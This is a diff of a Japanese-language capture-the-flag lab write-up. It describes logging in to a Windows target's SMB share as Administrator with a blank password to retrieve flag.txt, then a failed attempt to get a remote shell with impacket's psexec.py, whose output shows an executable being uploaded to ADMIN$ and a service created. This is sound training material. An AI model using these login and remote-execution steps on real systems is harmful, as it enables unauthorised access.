@@ -40,7 +40,7 @@ Nmap done: 1 IP address (1 host up) scanned in 73.04 seconds
 
 ## Access
 
-SMBに繋いでみる。
+#SMB に #smbclient で繋いでみる。
 Windows機なので、iD:Administrator として、パスワードは空で入れた。
 AdministratorはWindowsでは大きな権限を与えらているので、試してみる価値は高い。
 
@@ -81,9 +81,12 @@ smb: \Users\Administrator\Desktop\> get flag.txt
 ```
 
 
-## Access ver.2
+## Access (こっちは成功しない)
 
-#impacket というpythonライブラリでWindowsにアクセスすることもできる。
+#impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
+
+公式ページを見ると、impacketはいろいろな攻撃に利用できそう。
+https://www.secureauth.com/labs/open-source-tools/impacket/
 
 まずは、 impacketをインストールする。
 ```text
@@ -96,5 +99,20 @@ $ python3 ./setup.py install
 ┌──(kali㉿kali)-[~/tool/impacket]
 └─$ psexec.py administrator:@10.129.59.146
 
+Impacket v0.9.25.dev1+20211027.123255.1dad8f7f - Copyright 2021 SecureAuth Corporation
 
+Password:
+[*] Requesting shares on 10.129.59.146.....
+[*] Found writable share ADMIN$
+[*] Uploading file plXlqviE.exe
+[*] Opening SVCManager on 10.129.59.146.....
+[*] Creating service sZsS on 10.129.59.146.....
+[*] Starting service sZsS.....
+[*] Opening SVCManager on 10.129.59.146.....
+[-] Error performing the uninstallation, cleaning up
+                                                        
 ```
+
+Errorとなっている。
+ADMIN$に実行ファイルをアップロードしてリモートサービスとして動かすようだが、実行失敗した。
+ADMIN$で、実行できない作りになっている？
